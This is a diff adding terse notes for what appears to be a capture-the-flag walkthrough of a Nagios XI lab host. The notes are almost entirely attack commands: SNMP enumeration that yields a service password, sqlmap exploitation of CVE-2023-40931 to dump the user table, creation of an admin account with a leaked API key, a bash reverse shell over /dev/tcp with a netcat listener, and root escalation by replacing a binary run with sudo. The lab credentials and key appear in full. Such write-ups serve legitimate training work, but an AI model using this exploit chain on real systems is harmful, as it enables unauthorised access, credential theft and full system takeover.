@@ -1,0 +1,16 @@
+udp-scan: snmp
+$ snmpwalk -v2c -c public nagios.monitored.htb
+svc XjH7VCehowpR1xZB
+
+Nagios: CVE-2023-40931
+$ sqlmap -u "https://nagios.monitored.htb//nagiosxi/admin/banner_message-ajaxhelper.php?action=acknowledge_banner_message&id=3&token=$(curl -ksX POST https://nagios.monitored.htb/nagiosxi/api/v1/authenticate -d 'username=svc&password=XjH7VCehowpR1xZB&valid_min=500' | awk -F'"' '{print $12}')" --level 5 --risk 3 -p id --batch -D nagiosxi --dump -T xi_users
+
+$ curl -XPOST --insecure "https://nagios.monitored.htb/nagiosxi/api/v1/system/user?apikey=IudGPHd9pEKiee9MkJ7ggPD89q3YndctnPeRQOmS2PQ7QIrbJEomFVG6Eut9CHLL&pretty=1" -d "username=myadmin&password=myadmin&name=myadmin&email=myadmin@localhost&auth_level=admin"
+
+Core Config Manager > Commands > New
+--> bash -c 'bash -i >& /dev/tcp/ip/port 0>&1'
+$ nc -lvnp 4554
+service > new > <command> > run
+
+/usr/local/nagios/bin/npcd --> replace
+nagios$ sudo /usr/local/nagiosxi/scripts/manage_services.sh restart npcd
